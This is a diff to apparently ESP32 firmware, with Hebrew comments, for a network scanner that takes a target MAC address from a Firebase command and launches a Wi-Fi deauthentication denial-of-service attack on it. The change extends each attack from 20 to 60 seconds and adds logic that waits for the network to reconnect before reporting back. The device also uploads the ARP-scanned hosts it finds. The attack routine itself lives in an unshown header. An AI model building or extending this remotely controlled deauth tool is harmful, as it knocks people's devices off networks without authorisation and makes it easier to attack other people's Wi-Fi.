@@ -22,7 +22,7 @@
 #include "public_ip.h"
 #include "u8g2.h"
 #include "u8g2_esp32_hal.h"
-#include "attack.h" // <--- הייבוא החדש
+#include "attack.h" // <--- הייבוא החשוב
 
 static const char *TAG = "Network_Scanner";
 
@@ -65,32 +65,42 @@ void parse_mac_string(const char *str, uint8_t *mac) {
     }
 }
 
-// --- אינטגרציה של התקפת ה-DoS מהקבצים החדשים ---
+// --- פונקציית ההתקפה המשולבת ---
 void perform_deauth_attack(const char *target_mac_str) {
-    ESP_LOGW(TAG, "!!! PREPARING BOMB ATTACK ON: %s !!!", target_mac_str);
+    ESP_LOGW(TAG, "!!! PREPARING EXTENDED BOMB ATTACK ON: %s !!!", target_mac_str);
     update_display("ATTACKING:", target_mac_str);
 
-    // 1. השגת מידע על הראוטר (כדי לדעת את ה-BSSID והערוץ)
     wifi_ap_record_t ap_info;
     if (esp_wifi_sta_get_ap_info(&ap_info) != ESP_OK) {
-        ESP_LOGE(TAG, "Failed to get AP info - Cannot Attack without BSSID");
+        ESP_LOGE(TAG, "Failed to get AP info - Cannot Attack");
         return;
     }
 
-    // 2. הכנת נתוני ההתקפה
     attack_target_t target;
-    parse_mac_string(target_mac_str, target.target_mac); // המטרה
-    memcpy(target.ap_mac, ap_info.bssid, 6);             // הראוטר
-    target.channel = ap_info.primary;                    // הערוץ
+    parse_mac_string(target_mac_str, target.target_mac);
+    memcpy(target.ap_mac, ap_info.bssid, 6);
+    target.channel = ap_info.primary;
 
-    // 3. ביצוע ההתקפה (הפונקציה הזו מנתקת את ה-WiFi, תוקפת, ומתחברת מחדש)
-    // משך התקפה: 20 שניות
-    attack_dos_start(&target, 20);
+    // --- ביצוע התקפה ארוכה של 60 שניות ---
+    attack_dos_start(&target, 60);
 
-    // 4. עדכון פיירבייס שההתקפה הסתיימה
-    // (החיבור ל-WiFi חודש בתוך attack_dos_start)
-    vTaskDelay(pdMS_TO_TICKS(2000)); // זמן להתייצבות החיבור
-    ESP_LOGI(TAG, "Reporting finish to Firebase...");
+    // --- המתנה חכמה לכתובת IP ---
+    ESP_LOGI(TAG, "Waiting for network stability and IP...");
+    tcpip_adapter_ip_info_t ip_info;
+    int retry_ip = 0;
+    while (retry_ip < 20) { // מחכה עד 20 שניות ל-IP
+        if (tcpip_adapter_get_ip_info(TCPIP_ADAPTER_IF_STA, &ip_info) == ESP_OK && ip_info.ip.addr != 0) {
+            ESP_LOGI(TAG, "IP obtained: " IPSTR, IP2STR(&ip_info.ip));
+            break;
+        }
+        vTaskDelay(pdMS_TO_TICKS(1000));
+        retry_ip++;
+    }
+
+    // נותן עוד 2 שניות ליתר ביטחון שה-TLS יתייצב
+    vTaskDelay(pdMS_TO_TICKS(2000));
+
+    ESP_LOGI(TAG, "Updating Firebase...");
     firebase_set_data("commands/attack_target", "NONE"); 
     
     update_display("Attack Finished", "Scan Resuming...");
@@ -189,7 +199,7 @@ void send_arp_full_scan(char * from_ip) {
                     eth_ret->addr[0], eth_ret->addr[1], eth_ret->addr[2],
                     eth_ret->addr[3], eth_ret->addr[4], eth_ret->addr[5]);
             
-            // שליחה לפיירבייס - האתר ישלים את היצרן
+            // שליחה לפיירבייס
             firebase_send_device(ipaddr_ntoa(&test_ip), mac, "");
             
             ESP_LOGI(TAG, "Found: IP=%s MAC=%s", test, mac);
